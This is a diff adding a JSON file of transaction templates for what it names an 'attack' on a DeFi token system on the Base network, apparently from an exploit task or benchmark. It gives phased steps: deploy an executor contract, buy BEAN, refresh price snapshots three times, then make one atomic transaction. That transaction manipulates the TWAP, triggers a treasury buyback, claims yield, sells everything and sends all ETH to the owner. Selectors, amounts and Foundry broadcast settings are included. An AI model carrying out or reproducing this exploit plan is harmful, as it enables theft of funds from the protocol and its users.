@@ -1,0 +1,47 @@
+{
+  "chainId": 8453,
+  "network": "Base",
+  "note": "Unsigned templates only. Run PHASE=deploy once, save the deployed Ex316Executor address as EXECUTOR, then PHASE=buy, three PHASE=refresh calls each >=6 blocks after the previous Bean snapshot update, then PHASE=attack. The Foundry script reads PRIVATE_KEY/RPC_URL from env and broadcasts only with CONFIRM_BROADCAST=YES.",
+  "transactions": [
+    {
+      "phase": "deploy",
+      "step": 1,
+      "from": "<derived from PRIVATE_KEY>",
+      "to": null,
+      "valueWei": "0",
+      "data": "<Ex316Executor creation bytecode (use forge script PHASE=deploy --broadcast; contract has no constructor args)>",
+      "function": "Ex316Executor.constructor()",
+      "notes": "Deploy the executor owned by the sender EOA. Record the deployed address from tx receipt/event as EXECUTOR."
+    },
+    {
+      "phase": "buy",
+      "step": 1,
+      "from": "<derived from PRIVATE_KEY>",
+      "to": "<EXECUTOR>",
+      "valueWei": "320000000000000000",
+      "data": "0xa6f2ae3a",
+      "function": "buy()",
+      "notes": "Default BUY_ETH_WEI=320000000000000000 (0.32 ETH = ~$492.24 at pin ETH $1538.25). Requires >=6 blocks since last Bean tick snapshot update. Executor swaps ETH -> BEAN on Uniswap v4 BEAN/ETH pool (fee 1%, tickSpacing 200) and holds BEAN."
+    },
+    {
+      "phase": "refresh",
+      "step": 2,
+      "from": "<derived from PRIVATE_KEY>",
+      "to": "<EXECUTOR>",
+      "valueWei": "1000000000000",
+      "data": "0xf8ac93e8",
+      "function": "refresh()",
+      "notes": "Repeat 3 times, each tx mined >=6 blocks after the previous Bean snapshot update (Bean MIN_SNAPSHOT_INTERVAL=6). Each buys tiny BEAN worth 1e12 wei and updates one tick snapshot; after 3 refreshes 4 of 5 snapshots are new and canExecuteBuyback must still be false (Price deviation too high)."
+    },
+    {
+      "phase": "attack",
+      "step": 3,
+      "from": "<derived from PRIVATE_KEY>",
+      "to": "<EXECUTOR>",
+      "valueWei": "1000000000000",
+      "data": "0x9e5faafc",
+      "function": "attack()",
+      "notes": "Single atomic tx: tiny 5th snapshot refresh -> approve/deposit all BEAN into Staking -> Treasury.executeBuyback() (must be at/above 0.1 ETH threshold and TWAP-allowed) -> claimYield() -> withdraw(principal) -> sell all BEAN on v4 -> send all ETH to owner. Reverts atomically if threshold not reached or TWAP not allowed; retry later."
+    }
+  ]
+}
